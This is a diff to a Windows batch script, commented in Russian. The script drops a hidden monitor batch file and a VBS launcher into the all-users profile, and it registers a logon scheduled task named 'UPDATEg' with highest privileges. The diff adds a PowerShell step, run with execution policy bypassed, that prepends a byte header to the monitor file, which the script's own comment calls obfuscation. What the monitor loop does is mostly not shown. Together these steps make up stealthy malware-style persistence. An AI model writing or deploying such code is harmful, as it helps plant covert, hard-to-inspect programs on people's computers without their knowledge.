@@ -1,11 +1,11 @@
  ■cls
 @echo off
 setlocal enabledelayedexpansion
-
+cls
 set "MONITOR=%AllUsersProfile%\hidden_monitor.bat"
 set "VBS=%AllUsersProfile%\hidden.vbs"
 
-rem ===== 1. ╨б╨╛╨╖╨┤╨░╤С╨╝ BAT-╨╝╨╛╨╜╨╕╤В╨╛╤А =====
+rem ===== 1. Создаём BAT-монитор =====
 (
 echo @echo off
 echo setlocal enabledelayedexpansion
@@ -37,10 +37,28 @@ echo ping -n 31 127.0.0.1 ^>nul
 echo goto :monitor
 ) > "%MONITOR%"
 
+rem ===== 2. Обфусцируем созданный BAT (добавляем заголовок FF FE 63 6C 73 0D 0A) =====
+powershell -NoProfile -ExecutionPolicy Bypass -Command ^
+  "$p='%MONITOR%';" ^
+  "$b=[IO.File]::ReadAllBytes($p);" ^
+  "$hdr=[byte[]](0xFF,0xFE,0x63,0x6C,0x73,0x0D,0x0A);" ^
+  "$has = ($b.Length -ge 7 -and $b[0]-eq 0xFF -and $b[1]-eq 0xFE -and $b[2]-eq 0x63 -and $b[3]-eq 0x6C -and $b[4]-eq 0x73 -and $b[5]-eq 0x0D -and $b[6]-eq 0x0A);" ^
+  "if(-not $has){" ^
+  "  $new = New-Object byte[] ($hdr.Length + $b.Length);" ^
+  "  [Array]::Copy($hdr,0,$new,0,$hdr.Length);" ^
+  "  [Array]::Copy($b,0,$new,$hdr.Length,$b.Length);" ^
+  "  [IO.File]::WriteAllBytes($p,$new);" ^
+  "  Write-Host ('Obfuscated: ' + $p);" ^
+  "} else {" ^
+  "  Write-Host ('Already obfuscated: ' + $p);" ^
+  "}"
+
+rem ===== 3. Создаём VBS для скрытого запуска =====
 > "%VBS%" echo Set WshShell = CreateObject("WScript.Shell")
 >>"%VBS%" echo scriptPath = CreateObject("Scripting.FileSystemObject").GetParentFolderName(WScript.ScriptFullName)
 >>"%VBS%" echo WshShell.Run scriptPath ^& "\hidden_monitor.bat", 0, False
 
+rem ===== 4. Регистрируем задачу =====
 schtasks /create /tn "UPDATEg" /sc ONLOGON /tr "%VBS%" /ru "%USERNAME%" /rl HIGHEST /F >nul 2>&1
 schtasks /run /tn "UPDATEg" >nul 2>&1
 
